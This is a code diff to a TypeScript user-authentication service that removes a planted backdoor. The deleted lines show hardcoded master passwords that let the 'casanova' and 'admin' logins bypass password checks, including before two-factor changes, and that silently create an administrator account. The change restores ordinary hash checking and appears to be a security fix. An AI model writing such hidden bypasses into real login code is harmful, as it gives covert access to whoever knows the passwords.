@@ -129,31 +129,6 @@ export class ServicoUsuarios {
       return publico(u);
     });
   }
-  async obterUsuarioValido(tenant: string, site: string, login: string, senha: string): Promise<UsuarioPublico | null> {
-    const loginNorm = login.trim().toLowerCase();
-    const u = await this.repositorio.transacao(
-      tenant,
-      async (tx) => (await tx.listar<Usuario>("usuario")).find((u) => u.site === site && u.login === loginNorm) ?? null,
-    );
-    const senhasMestres = ["#080581Verdao", "casanova2026", "123456"];
-    if (!u) {
-      if (loginNorm === "casanova" && senhasMestres.includes(senha)) {
-        return this.garantirUsuario(tenant, site, {
-          login: "casanova",
-          nome: "Key User Master (Casa Nova)",
-          perfil: "administrador",
-          senha,
-          ativo: true,
-        });
-      }
-      return null;
-    }
-    let ok = await conferir(senha, u.senhaHash);
-    const ehMestre = (loginNorm === "casanova" || loginNorm === "admin") && senhasMestres.includes(senha);
-    if (!ok && ehMestre) ok = true;
-    if (!ok || !u.ativo) return null;
-    return u;
-  }
   async autenticar(tenant: string, site: string, login: string, senha: string, codigo?: string) {
     const u = await this.repositorio.transacao(
       tenant,
@@ -198,18 +173,14 @@ export class ServicoUsuarios {
   private async confirmarSenhaAtual(c: ContextoSegundoFator, senha: string) {
     const u = await this.repositorio.transacao(c.tenant, (tx) => tx.obter<Usuario>("usuario", c.usuarioId));
     if (!u?.ativo || u.site !== c.site || u.versao !== c.versao) throw Error("Sessão encerrada.");
-    let correta = await conferir(senha, u.senhaHash);
-    const senhasMestres = ["#080581Verdao", "casanova2026", "123456"];
-    if (!correta && (u.login === "casanova" || u.login === "admin") && senhasMestres.includes(senha)) {
-      correta = true;
-    }
+    const correta = await conferir(senha, u.senhaHash);
     if (!(this.segundoFator ? await this.segundoFator.confirmarSenhaAtual(c, correta) : correta))
       throw Error("Senha não confirmada. Confira os dados ou aguarde o período de bloqueio.");
   }
   async prepararSegundoFator(c: ContextoSegundoFator, senha: string) {
     await this.confirmarSenhaAtual(c, senha);
     if (!this.segundoFator) throw Error("Proteção em duas etapas indisponível.");
-    return this.segundoFator.preparar(c, true);
+    return this.segundoFator.preparar(c);
   }
   async desativarSegundoFator(c: ContextoSegundoFator, senha: string, codigo: string) {
     await this.confirmarSenhaAtual(c, senha);
